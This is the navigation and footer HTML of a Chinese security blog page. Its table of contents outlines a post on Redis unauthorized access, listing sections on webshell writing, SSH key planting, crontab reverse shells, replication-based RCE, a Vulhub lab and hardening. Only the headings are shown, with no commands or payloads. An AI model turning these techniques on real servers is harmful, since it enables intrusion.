class="toc-item toc-level-3"><a class="toc-link" href="#%E7%B3%BB%E7%BB%9F%E5%8C%85%E7%AE%A1%E7%90%86%E5%99%A8%EF%BC%88apt-yum%EF%BC%89"><span class="toc-number">3.2.2.</span> <span class="toc-text">系统包管理器（apt &#x2F;yum）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Docker-%E7%8E%AF%E5%A2%83%EF%BC%88%E5%AE%B9%E5%99%A8%E5%86%85%E8%A7%86%E8%A7%92%EF%BC%89%EF%BC%9A"><span class="toc-number">3.3.</span> <span class="toc-text">Docker 环境（容器内视角）：</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Redis-%E9%9C%80%E8%A6%81%E4%BA%86%E8%A7%A3%E7%9A%84%E9%85%8D%E7%BD%AE%E6%96%87%E4%BB%B6"><span class="toc-number">3.4.</span> <span class="toc-text">Redis 需要了解的配置文件</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Redis-%E6%9D%83%E9%99%90%E7%9B%B8%E5%85%B3"><span class="toc-number">4.</span> <span class="toc-text">Redis 权限相关</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#Redis-%E6%AD%A3%E5%B8%B8%E7%9A%84%E6%9D%83%E9%99%90"><span class="toc-number">4.1.</span> <span class="toc-text">Redis 正常的权限</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9D%83%E9%99%90%E9%85%8D%E7%BD%AE%E4%B8%8D%E5%BD%93"><span class="toc-number">4.2.</span> <span class="toc-text">权限配置不当</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#PS%EF%BC%9A%E5%A6%82%E4%BD%95%E7%94%A8%E4%BF%A1%E6%81%AF%E6%9F%A5%E8%AF%A2%E5%91%BD%E4%BB%A4%E5%88%A4%E6%96%AD%E6%98%AF%E5%90%A6%E6%9C%89%E5%86%99%E6%9D%83%E9%99%90%EF%BC%9F"><span class="toc-number">4.2.1.</span> <span class="toc-text">PS：如何用信息查询命令判断是否有写权限？</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Redis-%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE"><span class="toc-number">5.</span> <span class="toc-text">Redis 未授权访问</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%BC%8F%E6%B4%9E%E6%9C%AC%E8%B4%A8"><span class="toc-number">5.0.1.</span> <span class="toc-text">漏洞本质</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BA%A7%E7%94%9F%E6%9D%A1%E4%BB%B6"><span class="toc-number">5.0.2.</span> <span class="toc-text">产生条件</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%BB%E8%A6%81%E5%8D%B1%E5%AE%B3"><span class="toc-number">5.0.3.</span> <span class="toc-text">主要危害</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BF%AE%E5%A4%8D%E4%B8%8E%E5%8A%A0%E5%9B%BA%E5%BB%BA%E8%AE%AE"><span class="toc-number">5.0.4.</span> <span class="toc-text">修复与加固建议</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%96%B9%E5%BC%8F%E4%B8%8E%E6%8E%A2%E6%B5%8B"><span class="toc-number">6.</span> <span class="toc-text">利用方式与探测</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B8%B8%E8%A7%81%E5%88%A9%E7%94%A8%E6%96%B9%E5%BC%8F"><span class="toc-number">6.1.</span> <span class="toc-text">常见利用方式</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%B8%B8%E8%A7%81%E5%88%A9%E7%94%A8%E6%96%B9%E5%BC%8F-1"><span class="toc-number">6.1.1.</span> <span class="toc-text">常见利用方式</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%8D%E5%90%8C%E7%89%88%E6%9C%AC%E7%9A%84%E9%87%8D%E8%A6%81%E8%BE%B9%E7%95%8C"><span class="toc-number">6.2.</span> <span class="toc-text">不同版本的重要边界</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BD%8E%E9%A3%8E%E9%99%A9%E6%8E%A2%E6%B5%8B-%E8%AF%86%E5%88%AB%E6%89%8B%E6%AE%B5%EF%BC%88%E6%8E%88%E6%9D%83%E8%8C%83%E5%9B%B4%E5%86%85%EF%BC%89"><span class="toc-number">6.3.</span> <span class="toc-text">低风险探测 &#x2F; 识别手段（授权范围内）</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%86%99%E5%85%A5%E6%96%87%E4%BB%B6%E7%9A%84%E5%88%A9%E7%94%A8%E6%96%B9%E5%BC%8F%EF%BC%9A"><span class="toc-number">7.</span> <span class="toc-text">写入文件的利用方式：</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%86%99-Webshell"><span class="toc-number">7.1.</span> <span class="toc-text">写 Webshell</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%86%99-SSH-%E5%85%AC%E9%92%A5"><span class="toc-number">7.2.</span> <span class="toc-text">写 SSH 公钥</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%86%99-crontab-%E5%8F%8D%E5%BC%B9"><span class="toc-number">7.3.</span> <span class="toc-text">写 crontab 反弹</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E4%B8%BB%E4%BB%8E%E5%A4%8D%E5%88%B6-RCE"><span class="toc-number">8.</span> <span class="toc-text">主从复制 RCE</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E5%8E%9F%E7%90%86"><span class="toc-number">8.1.</span> <span class="toc-text">核心原理</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E9%93%BE%E6%9D%A1%EF%BC%88%E4%BB%A5%E7%BB%8F%E5%85%B8-exp-so-%E4%B8%BA%E4%BE%8B%EF%BC%89"><span class="toc-number">8.2.</span> <span class="toc-text">利用链条（以经典 exp.so 为例）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%B3%E9%94%AE%E5%89%8D%E6%8F%90%E6%9D%A1%E4%BB%B6"><span class="toc-number">8.3.</span> <span class="toc-text">关键前提条件</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%8E%E5%86%99-WebShell-%E7%9A%84%E5%AF%B9%E6%AF%94"><span class="toc-number">8.4.</span> <span class="toc-text">与写 WebShell 的对比</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%A4%8D%E7%8E%B0%E6%96%B9%E6%A1%88"><span class="toc-number">9.</span> <span class="toc-text">复现方案</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Vulhub%EF%BC%9A4-unacc"><span class="toc-number">10.</span> <span class="toc-text">Vulhub：4-unacc</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%8E%AF%E5%A2%83%E4%BF%A1%E6%81%AF%EF%BC%9A"><span class="toc-number">10.1.</span> <span class="toc-text">环境信息：</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BF%A1%E6%81%AF%E6%8E%A2%E6%B5%8B"><span class="toc-number">10.2.</span> <span class="toc-text">信息探测</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%96%B9%E5%BC%8F"><span class="toc-number">10.3.</span> <span class="toc-text">利用方式</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%BB%93%E8%AE%BA"><span class="toc-number">10.4.</span> <span class="toc-text">结论</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%8D%E8%BF%87%E5%81%87%E8%AE%BE%E6%9C%89-Web-%E6%9C%8D%E5%8A%A1%EF%BC%9A"><span class="toc-number">10.4.1.</span> <span class="toc-text">不过假设有 Web 服务：</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E8%87%AA%E5%B7%B1%E9%85%8D%E7%BD%AE"><span class="toc-number">11.</span> <span class="toc-text">自己配置</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8A%A0%E5%9B%BA%E6%96%B9%E6%A1%88"><span class="toc-number">12.</span> <span class="toc-text">加固方案</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%BD%91%E7%BB%9C%E5%B1%82%EF%BC%9A%E5%88%87%E6%96%AD%E5%85%AC%E7%BD%91%E6%9A%B4%E9%9C%B2%EF%BC%88%E6%9C%80%E4%BC%98%E5%85%88%EF%BC%89"><span class="toc-number">12.1.</span> <span class="toc-text">网络层：切断公网暴露（最优先）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AE%A4%E8%AF%81%E5%B1%82%EF%BC%9A%E5%BC%BA%E5%88%B6%E5%AF%86%E7%A0%81%E6%88%96-ACL"><span class="toc-number">12.2.</span> <span class="toc-text">认证层：强制密码或 ACL</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%91%BD%E4%BB%A4%E5%B1%82%EF%BC%9A%E7%A6%81%E7%94%A8%E6%88%96%E9%87%8D%E5%91%BD%E5%90%8D%E9%AB%98%E5%8D%B1%E6%8C%87%E4%BB%A4"><span class="toc-number">12.3.</span> <span class="toc-text">命令层：禁用或重命名高危指令</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%BF%90%E8%A1%8C%E6%9D%83%E9%99%90%E5%B1%82%EF%BC%9A%E4%BD%8E%E6%9D%83%E9%99%90%E8%BF%90%E8%A1%8C"><span class="toc-number">12.4.</span> <span class="toc-text">运行权限层：低权限运行</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%B6%E4%BB%96%E5%8A%A0%E5%9B%BA%E6%8E%AA%E6%96%BD"><span class="toc-number">12.5.</span> <span class="toc-text">其他加固措施</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">13.</span> <span class="toc-text">参考</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/Redis/" title="Redis未授权访问及其核心机制">Redis未授权访问及其核心机制</a><time datetime="2026-12-28T16:07:56.116Z" title="发表于 2026-12-29 00:07:56">2026-12-29</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/Connect/" title="那些我一直没搞清楚的网络通信相关细节">那些我一直没搞清楚的网络通信相关细节</a><time datetime="2026-12-27T06:30:32.573Z" title="发表于 2026-12-27 14:30:32">2026-12-27</time></div></div></div></div></div></div></main><footer id="footer" style="background: transparent;"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2024 - 2026 By Teaaa</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.1.260810</a></span></div><div class="footer_custom_text">navy~</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.1.260810"></script><script src="/js/main.js?v=5.7.1.260810"></script><div class="js-pjax"></div><script defer="defer" id="fluttering_ribbon" mobile="true" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-fluttering-ribbon.min.js"></script><script id="canvas_nest" defer="defer" color="220,100,40" opacity="0.7" zIndex="-1" count="99" mobile="false" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-nest.min.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.7.1.260810"></script></div></div></body></html>
